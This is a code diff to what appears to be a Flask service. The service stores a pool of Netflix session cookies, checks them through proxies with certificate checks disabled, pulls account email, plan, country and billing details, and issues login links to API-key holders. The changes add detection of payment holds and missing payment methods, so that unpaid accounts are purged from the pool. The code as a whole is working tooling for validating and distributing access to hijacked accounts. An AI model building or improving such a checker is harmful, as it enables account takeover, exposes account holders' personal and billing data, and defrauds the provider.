@@ -2,6 +2,7 @@
 import os, json, re, time, sqlite3, threading, urllib.parse, secrets, hashlib, logging, random
 from contextlib import contextmanager
 from concurrent.futures import ThreadPoolExecutor, as_completed
+from datetime import datetime, timezone, timedelta
 import requests
 from urllib3.exceptions import InsecureRequestWarning
 from flask import Flask, request, jsonify, send_from_directory
@@ -135,6 +136,14 @@ def _clean(s):
     s = re.sub(r"\\u([0-9a-fA-F]{4})", lambda m: chr(int(m.group(1), 16)), s)
     return s
 
+def _bool_label(v):
+    if v is None: return None
+    if isinstance(v, bool): return "Yes" if v else "No"
+    s = str(v).strip().lower()
+    if s in ("true", "yes", "1"): return "Yes"
+    if s in ("false", "no", "0"): return "No"
+    return None
+
 def hash_key(raw): return hashlib.sha256(raw.encode()).hexdigest()
 
 def create_api_key(label=None):
@@ -231,6 +240,18 @@ def fetch_token(netflix_id, proxy=None):
     if not tok: raise ValueError("no token in response")
     return tok
 
+def _deep(d, keys):
+    if isinstance(d, dict):
+        for k, v in d.items():
+            if k in keys and v not in (None, "", False): return v
+            r2 = _deep(v, keys)
+            if r2 is not None: return r2
+    elif isinstance(d, list):
+        for item in d:
+            r2 = _deep(item, keys)
+            if r2 is not None: return r2
+    return None
+
 def fetch_account_info(netflix_id, token, proxy=None):
     p = {"http": proxy, "https": proxy} if proxy else None
     headers = dict(BASE_HEADERS)
@@ -238,38 +259,39 @@ def fetch_account_info(netflix_id, token, proxy=None):
     headers["Authorization"] = f"Bearer {token}"
     headers["x-netflix.request.routing"] = '{"path":"/nq/mobile/nqios/~15.48.0/account","control_tag":"iosui_argo"}'
     params = dict(QUERY_PARAMS)
-    params["path"] = '["account","membershipStatus","currentPlan"]'
+    params["path"] = '["account","membershipStatus","currentPlan","growthAccount","currentProfile"]'
 
+    # Try iOS account endpoint
     try:
         r = requests.get(API_URL, params=params, headers=headers, timeout=15, verify=False, proxies=p)
         if r.status_code == 200:
             data = r.json()
-            def deep(d, keys):
-                if isinstance(d, dict):
-                    for k, v in d.items():
-                        if k in keys and v: return v
-                        r2 = deep(v, keys)
-                        if r2: return r2
-                elif isinstance(d, list):
-                    for item in d:
-                        r2 = deep(item, keys)
-                        if r2: return r2
-                return None
-            plan = deep(data, ["planName", "localizedPlanName"])
-            status = deep(data, ["membershipStatus"])
-            country = deep(data, ["countryOfSignUp", "currentCountry"])
+            plan = _deep(data, ["planName", "localizedPlanName"])
+            status = _deep(data, ["membershipStatus"])
+            country = _deep(data, ["countryOfSignUp", "countryOfSignup", "currentCountry"])
             if isinstance(country, dict): country = country.get("code")
-            email_obj = deep(data, ["emailAddress"])
+            email_obj = _deep(data, ["emailAddress"])
             email = email_obj.get("value") if isinstance(email_obj, dict) else email_obj
-            nb = deep(data, ["localDate", "nextBillingDate"])
-            if plan or email:
-                return {"plan": (plan or "").lower().replace("_", " ") or None,
-                        "country": (country or "").upper() if country else None,
-                        "email": _clean(email), "next_billing": _clean(nb),
-                        "membership_status": status}
+            nb = _deep(data, ["localDate", "nextBillingDate"])
+            hold = _deep(data, ["holdStatus", "isUserOnHold", "isOnHold", "pastDue", "isPastDue"])
+            pay_exists = _deep(data, ["paymentMethodExists"])
+            pay_type = _deep(data, ["paymentMethodType"])
+
+            if plan or email or status or hold is not None or pay_exists is not None:
+                return {
+                    "plan": (plan or "").lower().replace("_", " ") or None,
+                    "country": (country or "").upper() if country else None,
+                    "email": _clean(email),
+                    "next_billing": _clean(nb),
+                    "membership_status": status,
+                    "hold_status": _bool_label(hold),
+                    "payment_exists": _bool_label(pay_exists),
+                    "payment_type": pay_type,
+                }
     except Exception:
         pass
 
+    # Fallback: HTML scrape /account/membership
     web_headers = {
         "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
                       "(KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
@@ -301,12 +323,57 @@ def fetch_account_info(netflix_id, token, proxy=None):
             status = None
             m = re.search(r'"membershipStatus"\s*:\s*"([^"]+)"', t)
             if m: status = m.group(1)
-            return {"plan": plan, "country": country, "email": _clean(email),
-                    "next_billing": _clean(nb), "membership_status": status}
+            hold = None
+            m = re.search(r'"holdStatus"\s*:\s*(true|false)', t)
+            if m: hold = m.group(1) == "true"
+            pay_exists = None
+            m = re.search(r'"paymentMethodExists"\s*:\s*(true|false)', t)
+            if m: pay_exists = m.group(1) == "true"
+
+            # Language-agnostic banner detector
+            update_banner = bool(re.search(
+                r"(update.{0,30}payment|payment.{0,30}(required|failed|declined|method)|"
+                r"billing.{0,30}(issue|problem)|past.?due|"
+                r"atualize.{0,30}pagamento|mettez.{0,30}jour.{0,30}paiement|"
+                r"zahlungsmethode.{0,30}aktualisieren|actualiza.{0,30}pago|"
+                r"aggiorna.{0,30}pagamento)",
+                t, re.IGNORECASE))
+
+            return {
+                "plan": plan, "country": country, "email": _clean(email),
+                "next_billing": _clean(nb), "membership_status": status,
+                "hold_status": _bool_label(hold),
+                "payment_exists": _bool_label(pay_exists),
+                "payment_type": None,
+                "update_banner": update_banner,
+            }
     except Exception:
         pass
 
     return {}
+
+def _is_bad_account(info):
+    """Returns (True, reason) if the cookie should be rejected/deleted."""
+    status = (info.get("membership_status") or "").upper()
+    if status in ("ON_HOLD", "PAST_DUE", "SUSPENDED"):
+        return True, f"status={status}"
+    if info.get("hold_status") == "Yes":
+        return True, "hold_status=Yes"
+    if info.get("payment_exists") == "No":
+        return True, "no payment method on file"
+    if info.get("update_banner"):
+        return True, "payment update banner"
+
+    nb = info.get("next_billing")
+    if nb:
+        try:
+            parsed = datetime.strptime(nb.split("T")[0], "%Y-%m-%d").replace(tzinfo=timezone.utc)
+            if parsed < (datetime.now(timezone.utc) - timedelta(days=1)):
+                return True, f"billing overdue ({nb})"
+        except Exception:
+            pass
+
+    return False, None
 
 def add_cookie(raw_text, meta=None):
     ck = _parse_one(raw_text); nid = ck.get("NetflixId")
@@ -346,45 +413,35 @@ def _pick_random(plan=None, country=None):
     with db() as c: return c.execute(q, args).fetchone()
 
 def generate_link(api_key_id=None, plan=None, country=None, max_attempts=20):
-    attempts = 0
-    last_err = None
-    tried = set()
+    attempts = 0; last_err = None; tried = set()
 
     while attempts < max_attempts:
         row = _pick_random(plan, country)
         if not row:
             raise RuntimeError("No healthy cookies match your filters.")
-
         cid = row["id"]
         if cid in tried:
             if len(tried) >= pool_stats()["healthy"]:
                 raise RuntimeError(f"Pool exhausted: {last_err}")
             continue
-        tried.add(cid)
-        attempts += 1
+        tried.add(cid); attempts += 1
 
         try:
-            # 1. Fetch token
             token = fetch_token(row["netflix_id"])
-
-            # 2. Verify plan + status live before returning any link
             info = fetch_account_info(row["netflix_id"], token)
-            status = (info.get("membership_status") or "").upper()
-            actual_plan = (info.get("plan") or "").lower()
-
-            # On-hold / past-due / suspended → delete cookie, retry next
-            if status in ("ON_HOLD", "PAST_DUE", "SUSPENDED"):
-                last_err = f"on hold: {status}"
+            bad, reason = _is_bad_account(info)
+            if bad:
+                last_err = f"rejected: {reason}"
+                log.info("generate skip #%s — %s", cid, reason)
                 with _lock, db() as c:
                     c.execute("DELETE FROM cookies WHERE id=?", (cid,))
                 continue
 
-            # Plan mismatch → skip, do not evict
+            actual_plan = (info.get("plan") or "").lower()
             if plan and actual_plan and plan.lower() not in actual_plan:
                 last_err = f"plan mismatch (wanted {plan}, got {actual_plan})"
                 continue
 
-            # Build link, refresh metadata
             old_meta = json.loads(row["meta_json"] or "{}")
             fresh_meta = {
                 "plan": info.get("plan") or old_meta.get("plan"),
@@ -398,13 +455,8 @@ def generate_link(api_key_id=None, plan=None, country=None, max_attempts=20):
                           (time.time(), json.dumps(fresh_meta), cid))
                 cur = c.execute("INSERT INTO issued_tokens(cookie_id,api_key_id,token,url,created_at) VALUES(?,?,?,?,?)",
                                 (cid, api_key_id, token, url, time.time()))
-                return {
-                    "url": url,
-                    "cookie_id": cid,
-                    "attempts": attempts,
-                    "token_id": cur.lastrowid,
-                    "meta": fresh_meta,
-                }
+                return {"url": url, "cookie_id": cid, "attempts": attempts,
+                        "token_id": cur.lastrowid, "meta": fresh_meta}
 
         except Exception as e:
             last_err = str(e)
@@ -501,27 +553,25 @@ def run_checker(proxies_input):
             if status == "skip": continue
             if status == "ok":
                 info = data or {}
-                plan = (info.get("plan") or "").lower()
-                status_val = (info.get("membership_status") or "").upper()
-                if status_val in ("ON_HOLD", "PAST_DUE", "SUSPENDED"):
+                bad, reason = _is_bad_account(info)
+                if bad:
                     checker_state["deleted"] += 1
-                    checker_state["logs"].append(f"[{idx}/{total}] #{cid} DELETED (on hold)")
+                    checker_state["logs"].append(f"[{idx}/{total}] #{cid} DELETED ({reason})")
                     with _lock, db() as c: c.execute("DELETE FROM cookies WHERE id=?", (cid,))
-                elif plan in ("premium", "standard", "standard with ads", "standard with adverts", "standard_with_ads"):
-                    with _lock, db() as c:
-                        c.execute("UPDATE cookies SET meta_json=?, fail_count=0 WHERE id=?",
-                                  (json.dumps({
-                                      "plan": info.get("plan"),
-                                      "country": info.get("country"),
-                                      "email": info.get("email"),
-                                      "next_billing": info.get("next_billing"),
-                                  }), cid))
-                    checker_state["kept"] += 1
-                    checker_state["logs"].append(f"[{idx}/{total}] {info.get('email') or '?'} KEPT ({plan or '?'} · {info.get('country') or '?'})")
-                else:
-                    with _lock, db() as c: c.execute("UPDATE cookies SET fail_count=0 WHERE id=?", (cid,))
-                    checker_state["kept"] += 1
-                    checker_state["logs"].append(f"[{idx}/{total}] #{cid} KEPT (plan unknown)")
+                    checker_state["checked"] = idx
+                    if idx % 3 == 0 or idx == total: _save_state("checker", checker_state)
+                    continue
+                plan = (info.get("plan") or "").lower()
+                with _lock, db() as c:
+                    c.execute("UPDATE cookies SET meta_json=?, fail_count=0 WHERE id=?",
+                              (json.dumps({
+                                  "plan": info.get("plan"),
+                                  "country": info.get("country"),
+                                  "email": info.get("email"),
+                                  "next_billing": info.get("next_billing"),
+                              }), cid))
+                checker_state["kept"] += 1
+                checker_state["logs"].append(f"[{idx}/{total}] {info.get('email') or '?'} KEPT ({plan or '?'} · {info.get('country') or '?'})")
             else:
                 err = (data or "").lower()
                 if any(k in err for k in ("proxy", "timeout", "connect", "ssl")):
@@ -567,8 +617,8 @@ def run_importer(texts, proxies_input):
                 return ("proxyerr", None, None)
             return ("dead", None, None)
         info = fetch_account_info(nid, token, proxy=proxy)
-        status = (info.get("membership_status") or "").upper()
-        if status in ("ON_HOLD", "PAST_DUE", "SUSPENDED"):
+        bad, reason = _is_bad_account(info)
+        if bad:
             return ("dead", None, None)
         return ("live", chunk, info)
 
